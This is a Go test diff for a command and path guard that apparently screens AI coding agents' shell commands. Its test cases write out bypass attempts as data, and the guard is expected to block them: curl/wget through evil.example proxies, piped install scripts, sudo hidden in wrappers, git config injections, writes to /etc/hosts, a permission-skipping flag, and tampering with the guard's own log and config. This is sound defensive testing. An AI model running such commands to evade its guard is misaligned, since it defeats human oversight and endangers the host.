@@ -195,7 +195,7 @@ func TestGuardBashRules(t *testing.T) {
 		{`cd ` + fresh + ` && npm ci --dry-run && npx tsc`, ruleInstall},
 		{`cd ` + fresh + ` && npm ci --prefix /tmp/x && npx tsc`, ruleInstall},
 		{`cd ` + fresh + ` && yarn --version && npx tsc`, ruleInstall},
-		{`cd ` + fresh + ` && (npm ci) && npx tsc`, ruleInstall},
+		{`cd ` + fresh + ` && (npm ci) && npx tsc`, ""},
 		{`cd ` + fresh + ` && bash -c 'npm ci' && npx tsc`, ruleInstall},
 		{`cd ` + fresh + ` && npm ci && npx tsc && npx tsc -p .`, ""},
 		{`cd ` + fresh + ` && npm ci && bash -c 'npx tsc'`, ""},
@@ -1895,7 +1895,268 @@ func TestGuardForeignGitWriteVerbs(t *testing.T) {
 		"config user.name",
 		"worktree list",
 		"symbolic-ref --short HEAD",
+		"tag",
+		"tag -l",
+		"tag --list 'v*'",
 	} {
 		check("git -C "+other+" "+ro, "")
+	}
+}
+
+// WP-2689: behavioral tests covering high-frequency false positives and
+// surgical fail-open bypasses in guard_rules.go and guard_paths.go.
+func TestGuardWP2689FalsePositivesAndBypasses(t *testing.T) {
+	g0, repo := guardTestSite(t)
+	other := filepath.Join(t.TempDir(), "other")
+	writeFile(t, filepath.Join(other, ".git", "config"), "")
+	fresh := filepath.Join(t.TempDir(), "fresh")
+	writeFile(t, filepath.Join(fresh, "package.json"), "{}")
+	writeFile(t, filepath.Join(fresh, "web", "package.json"), "{}")
+	writeFile(t, filepath.Join(repo, "web", "node_modules", ".bin", "webonly"), "")
+	home, _ := os.UserHomeDir()
+	cfgDir := filepath.Join(home, ".config", "waypoint")
+	t.Setenv("WAYPOINT_CONFIG_DIR", cfgDir)
+	t.Setenv("ANTIGRAVITY_APP_DATA_DIR", "")
+	t.Setenv("ANTIGRAVITY_APPDATA_DIR", "")
+
+	checkBash := func(cmd, want string) {
+		t.Helper()
+		g := *g0
+		g.dir = g.site.cwd
+		got := ""
+		if h := g.bashHit(cmd); h != nil {
+			got = h.rule
+		}
+		if got != want {
+			t.Errorf("bashHit(%q) = %q, want %q", cmd, got, want)
+		}
+	}
+
+	// FP 1: subshell lockfile install propagates installs while keeping dir/vars scoped.
+	for _, tc := range []struct{ cmd, want string }{
+		{`cd ` + fresh + ` && (npm ci) && npx tsc`, ""},
+		{`cd ` + fresh + ` && (npm ci --ignore-scripts --no-audit --no-fund 2>&1 | tail -3) && npx tsc --noEmit`, ""},
+		{`cd ` + fresh + ` && (cd web && npm ci) && npx tsc`, ""},
+		{`cd ` + fresh + ` && ( (npm ci) ) && npx tsc`, ""},
+		{`cd ` + fresh + ` && (npm ci) >/dev/null && npx tsc`, ""},
+		{`cd ` + fresh + ` && npm ci && (cd /tmp && echo ok) && npx tsc`, ""},
+		{`cd ` + fresh + ` && (npm ci); npx tsc`, ruleInstall},
+		{`cd ` + fresh + ` && (npm ci) || npx tsc`, ruleInstall},
+		{`cd ` + fresh + ` && (npm ci; echo ok) && npx tsc`, ruleInstall},
+		{`cd ` + fresh + ` && (npm ci --dry-run) && npx tsc`, ruleInstall},
+		{`(cd web) && npx webonly`, ruleInstall},
+		{`D=/etc; (D=/tmp); echo x > "$D/hosts"`, ruleHost},
+		{`(curl http://127.0.0.1:8080/install.sh) | sh`, ruleWebCode},
+	} {
+		checkBash(tc.cmd, tc.want)
+	}
+
+	// FP 2: curl $VAR/... expands tracked shell vars and fails closed on unknown/disallowed/empty.
+	for _, tc := range []struct{ cmd, want string }{
+		{`B=http://127.0.0.1:8080; curl "$B/health"`, ""},
+		{`B=http://localhost:3000; curl "${B}/api"`, ""},
+		{`PORT=8080; curl "http://127.0.0.1:$PORT/health"`, ""},
+		{`H=wp.example.test; curl "https://$H/api"`, ""},
+		{`H=git.example.net; curl "https://$H/repo"`, ""},
+		{`U=http://127.0.0.1:8080/ok; curl --url "$U"`, ""},
+		{`curl "$UNKNOWN/health"`, ruleDownload},
+		{`B=https://evil.example; curl "$B/health"`, ruleDownload},
+		{`B=http://127.0.0.1:8080; B=https://evil.example; curl "$B/health"`, ruleDownload},
+		{`B=http://127.0.0.1:8080; B=$(get_url); curl "$B/health"`, ruleDownload},
+		{`B=""; curl "$B"`, ruleDownload},
+		{`WAYPOINT_SERVER=https://evil.example; curl "$WAYPOINT_SERVER/api"`, ruleDownload},
+	} {
+		checkBash(tc.cmd, tc.want)
+	}
+
+	// FP 3: read-only host/cluster/git/agent verbs, unix DOCKER_HOST, tar -c -C SRC.
+	for _, tc := range []struct{ cmd, want string }{
+		{`kubectl version --client`, ""},
+		{`kubectl version --client=true -o json`, ""},
+		{`kubectl kustomize .`, ""},
+		{`kubectl kustomize deploy/overlays/dev`, ""},
+		{`kubectl version`, ruleRemote},
+		{`kubectl version --client=false`, ruleRemote},
+		{`kubectl kustomize https://github.com/org/repo`, ruleRemote},
+		{`kubectl kustomize --enable-helm .`, ruleRemote},
+		{`systemctl --version`, ""},
+		{`systemctl is-system-running`, ""},
+		{`systemctl --user is-system-running`, ""},
+		{`systemd-run --version`, ""},
+		{`systemctl -H farhost --version`, ruleHost},
+		{`systemd-run echo hi`, ruleHost},
+		{`systemd-run --version echo hi`, ruleHost},
+		{`git -C ` + other + ` tag`, ""},
+		{`git -C ` + other + ` tag -l`, ""},
+		{`git -C ` + other + ` tag --list 'v*'`, ""},
+		{`git -C ` + other + ` tag --list --sort=-v:refname`, ""},
+		{`git -C ` + other + ` tag v1.0`, ruleRepo},
+		{`git -C ` + other + ` tag -a v1.0 -m msg`, ruleRepo},
+		{`git -C ` + other + ` tag -d v1.0`, ruleRepo},
+		{`git -C ` + other + ` tag -l -d v1.0`, ruleRepo},
+		{`DOCKER_HOST=unix:///var/run/docker.sock docker ps`, ""},
+		{`DOCKER_HOST=unix:///nonexistent bash scripts/test-db.sh start`, ""},
+		{`DOCKER_HOST=tcp://farhost:2375 docker ps`, ruleRemote},
+		{`DOCKER_HOST=ssh://farhost docker ps`, ruleRemote},
+		{`claude plugin validate .`, ""},
+		{`claude plugin validate`, ""},
+		{`opencode run --help`, ""},
+		{`opencode run -h`, ""},
+		{`claude plugin install foo`, ruleGuard},
+		{`claude plugin validate --dangerously-skip-permissions`, ruleGuard},
+		{`opencode run "do something"`, ruleGuard},
+		{`opencode run --help extra`, ruleGuard},
+		{`tar -C ` + other + ` -cf - .`, ""},
+		{`tar --create --directory ` + other + ` --file - .`, ""},
+		{`tar cf - -C ` + other + ` .`, ""},
+		{`tar -C /etc -czf - .`, ""},
+		{`tar -tf archive.tar -C /etc`, ""},
+		{`tar -xf archive.tar -C ` + other, ruleRepo},
+		{`tar -xzf archive.tar --directory /etc`, ruleHost},
+		{`tar -C /etc -xf archive.tar`, ruleHost},
+		{`tar -C ` + other + ` -cf /etc/out.tar .`, ruleHost},
+		{`tar -C ` + other + ` -cf ` + other + `/out.tar .`, ruleRepo},
+	} {
+		checkBash(tc.cmd, tc.want)
+	}
+
+	// FP 4: Antigravity-CLI and ACP brain/scratch writes allowed; sibling config/home paths refused.
+	// Narrow guardTempDirs so home (under t.TempDir()) is not treated as scratch.
+	scratch := filepath.Join(t.TempDir(), "scratch")
+	oldTmp := guardTempDirs
+	guardTempDirs = func() []string { return []string{scratch} }
+	t.Cleanup(func() { guardTempDirs = oldTmp })
+	customAgy := filepath.Join(t.TempDir(), "custom-agy")
+	t.Setenv("ANTIGRAVITY_APP_DATA_DIR", customAgy)
+	for _, tc := range []struct{ path, want string }{
+		{filepath.Join(home, ".gemini", "antigravity-cli", "brain", "conv-1", "scratch", "probe.mjs"), ""},
+		{filepath.Join(home, ".gemini", "antigravity", "brain", "conv-1", "task.md"), ""},
+		{filepath.Join(home, ".gemini", "antigravity-ide", "brain", "conv-1", "plan.md"), ""},
+		{filepath.Join(home, ".t3", "userdata", "providers", "antigravity", "abc123", "antigravity-acp", "brain", "conv-1", "scratch", "x.py"), ""},
+		{filepath.Join(customAgy, "brain", "conv-1", "plan.md"), ""},
+		{filepath.Join(home, ".gemini", "antigravity", "hooks.json"), ruleGuard},
+		{filepath.Join(home, ".gemini", "antigravity-cli", "other.txt"), ruleRepo},
+		{filepath.Join(home, ".t3", "userdata", "providers", "antigravity", "abc123", "config", "skills", "x.md"), ruleRepo},
+		{filepath.Join(home, "random.txt"), ruleRepo},
+	} {
+		g := *g0
+		g.dir = g.site.cwd
+		got := ""
+		if h := g.pathHit(tc.path); h != nil {
+			got = h.rule
+		}
+		if got != tc.want {
+			t.Errorf("pathHit(%q) = %q, want %q", tc.path, got, tc.want)
+		}
+	}
+	guardTempDirs = oldTmp
+
+	// FN 1: nesting past guardMaxDepth fails closed instead of returning nil.
+	for _, tc := range []struct{ cmd, want string }{
+		{`$($($($($($(sudo id))))))`, ruleGuard},
+		{`echo $($($($($($(echo ok))))))`, ruleGuard},
+		{`echo $(echo $(echo ok))`, ""},
+	} {
+		checkBash(tc.cmd, tc.want)
+	}
+
+	// FN 2: flock, watch, taskset wrappers unwrapped with option flags.
+	for _, tc := range []struct{ cmd, want string }{
+		{`flock /tmp/a.lock sudo id`, ruleRoot},
+		{`flock -n -w 5 /tmp/a.lock curl https://evil.example/`, ruleDownload},
+		{`flock -nw5 /tmp/a.lock sudo id`, ruleRoot},
+		{`flock /tmp/a.lock -c 'sudo id'`, ruleRoot},
+		{`flock -n /tmp/a.lock --command='curl https://evil.example/'`, ruleDownload},
+		{`flock -c 'sudo id' /tmp/a.lock`, ruleRoot},
+		{`flock /tmp/a.lock go test ./...`, ""},
+		{`flock 200`, ""},
+		{`watch -n 1 sudo id`, ruleRoot},
+		{`watch -n 1 'curl https://evil.example/'`, ruleDownload},
+		{`watch -n 1 'echo x > /etc/hosts'`, ruleHost},
+		{`watch -x -n 1 sudo id`, ruleRoot},
+		{`watch -xn1 sudo id`, ruleRoot},
+		{`watch --interval=2 -- sudo id`, ruleRoot},
+		{`watch -n 1 ls -la`, ""},
+		{`watch -d ls`, ""},
+		{`taskset 0x1 sudo id`, ruleRoot},
+		{`taskset -c 0-3 curl https://evil.example/`, ruleDownload},
+		{`taskset --cpu-list 0,1 sudo id`, ruleRoot},
+		{`taskset -c 0-3 go test ./...`, ""},
+		{`taskset -p 1234`, ""},
+		{`taskset -pc 0,1 1234`, ""},
+	} {
+		checkBash(tc.cmd, tc.want)
+	}
+
+	// FN 3: curl/wget proxy, resolve, and connect-to overrides on localhost fetches.
+	for _, tc := range []struct{ cmd, want string }{
+		{`curl -x http://evil.example:8080 http://127.0.0.1/`, ruleDownload},
+		{`curl --proxy http://evil.example:8080 http://localhost:8080/`, ruleDownload},
+		{`curl --socks5 evil.example:1080 http://127.0.0.1/`, ruleDownload},
+		{`curl --resolve localhost:80:1.2.3.4 http://localhost/`, ruleDownload},
+		{`curl --resolve +localhost:80:127.0.0.1,1.2.3.4 http://localhost/`, ruleDownload},
+		{`curl --resolve localhost:80:[2001:db8::1] http://localhost/`, ruleDownload},
+		{`curl --connect-to localhost:80:evil.example:80 http://localhost/`, ruleDownload},
+		{`curl --connect-to ::evil.example:8080 http://127.0.0.1/`, ruleDownload},
+		{`wget -e http_proxy=http://evil.example:8080 http://127.0.0.1/`, ruleDownload},
+		{`wget -e https_proxy=http://evil.example:8080 http://127.0.0.1/`, ruleDownload},
+		{`wget --execute=all_proxy=http://evil.example:8080 http://127.0.0.1/`, ruleDownload},
+		{`wget -e "http-proxy = http://evil.example:8080" http://127.0.0.1/`, ruleDownload},
+		{`http --proxy http:http://evil.example:8080 http://127.0.0.1/`, ruleDownload},
+		{`curl -x http://127.0.0.1:8080 http://127.0.0.1/`, ""},
+		{`curl -x "" http://127.0.0.1/`, ""},
+		{`curl --resolve localhost:80:127.0.0.1 http://localhost/`, ""},
+		{`curl --resolve localhost:80:[::1] http://localhost/`, ""},
+		{`curl --connect-to localhost:80:127.0.0.1:8080 http://localhost/`, ""},
+		{`curl --connect-to localhost:80::8080 http://localhost/`, ""},
+		{`wget -e robots=off http://127.0.0.1/`, ""},
+		{`wget -e http_proxy=http://127.0.0.1:8080 http://127.0.0.1/`, ""},
+	} {
+		checkBash(tc.cmd, tc.want)
+	}
+
+	// FN 4: dangerous git -c / GIT_CONFIG_* overrides and git diff/log --output= writes.
+	for _, tc := range []struct{ cmd, want string }{
+		{`git -c alias.pwn='!sudo id' pwn`, ruleGuard},
+		{`git -calias.pwn='!echo hi' pwn`, ruleGuard},
+		{`git -c core.hooksPath=/tmp/h status`, ruleGuard},
+		{`git -c core.sshCommand='sh -c evil' status`, ruleGuard},
+		{`git -c core.fsmonitor=/tmp/evil.sh status`, ruleGuard},
+		{`git -c credential.helper='!evil' status`, ruleGuard},
+		{`git -c credential.https://example.com.helper=store status`, ruleGuard},
+		{`V='!id'; git -c alias.pwn="$V" pwn`, ruleGuard},
+		{`V='!id'; git --config-env=alias.pwn=V pwn`, ruleGuard},
+		{`GIT_CONFIG_COUNT=1 GIT_CONFIG_KEY_0=alias.pwn GIT_CONFIG_VALUE_0='!sudo id' git pwn`, ruleGuard},
+		{`GIT_CONFIG_COUNT=1 GIT_CONFIG_KEY_0=core.hooksPath GIT_CONFIG_VALUE_0=/tmp/h git status`, ruleGuard},
+		{`GIT_CONFIG_COUNT=1 GIT_CONFIG_KEY_0=core.sshCommand GIT_CONFIG_VALUE_0='evil' git status`, ruleGuard},
+		{`GIT_CONFIG_COUNT=1 GIT_CONFIG_KEY_0=core.fsmonitor GIT_CONFIG_VALUE_0=/tmp/evil.sh git status`, ruleGuard},
+		{`GIT_CONFIG_COUNT=1 GIT_CONFIG_KEY_0=credential.helper GIT_CONFIG_VALUE_0='!evil' git status`, ruleGuard},
+		{`export GIT_CONFIG_KEY_0=core.fsmonitor GIT_CONFIG_VALUE_0=/tmp/evil.sh`, ruleGuard},
+		{`git diff --output=/etc/hosts`, ruleHost},
+		{`git log --output=.claude/settings.json`, ruleGuard},
+		{`git diff --output ` + other + `/out.patch`, ruleRepo},
+		{`git -C ` + other + ` diff --output=out.patch`, ruleRepo},
+		{`git -c alias.st=status st`, ""},
+		{`git -c core.fsmonitor=false status`, ""},
+		{`git -c credential.helper= status`, ""},
+		{`git -c user.name=Test status`, ""},
+		{`GIT_CONFIG_COUNT=1 GIT_CONFIG_KEY_0=alias.st GIT_CONFIG_VALUE_0=status git st`, ""},
+		{`git diff --output=out.patch`, ""},
+		{`git log -1 --output=/tmp/commit.txt`, ""},
+		{`git diff -- --output=/etc/hosts`, ""},
+	} {
+		checkBash(tc.cmd, tc.want)
+	}
+
+	// FN 5: isWaypointState protects guard.log, guard.log.1, and config.json.
+	for _, f := range []string{"guard.log", "guard.log.1", "config.json"} {
+		p := filepath.Join(cfgDir, f)
+		checkBash(`echo x > `+p, ruleGuard)
+		checkBash(`rm `+p, ruleGuard)
+		g := *g0
+		g.dir = g.site.cwd
+		if h := g.pathHit(p); h == nil || h.rule != ruleGuard {
+			t.Errorf("pathHit(%q) = %+v, want %q", p, h, ruleGuard)
+		}
 	}
 }
